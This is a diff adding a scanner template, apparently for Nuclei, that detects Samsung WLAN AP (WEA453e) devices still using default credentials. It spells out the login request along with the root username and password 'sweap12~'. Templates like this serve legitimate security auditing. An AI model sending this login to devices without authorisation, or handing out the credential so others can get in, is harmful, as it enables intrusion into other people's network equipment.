@@ -1,0 +1,41 @@
+id: samsung-wlan-default-login
+name: Samsung Wlan AP (WEA453e) Default Login
+author: pikpikcu
+severity: high
+description: Samsung Wlan AP (WEA453e) default root credentials were discovered.
+tags:
+- samsung
+- default-login
+- vuln
+- nuclei
+references:
+- https://securityforeveryone.com/tools/samsung-wlan-ap-wea453e-default-credentials-scanner
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /main.ehp HTTP/1.1
+
+    Host: {{Host}}
+
+
+    httpd;General;lang=en&login_id={{username}}&login_pw={{password}}'
+  attack: pitchfork
+  payloads:
+    username:
+    - root
+    password:
+    - sweap12~
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - document.formParent2.changepasswd1.value
+    - passwd_change.ehp
+  - type: status
+    status:
+    - 200
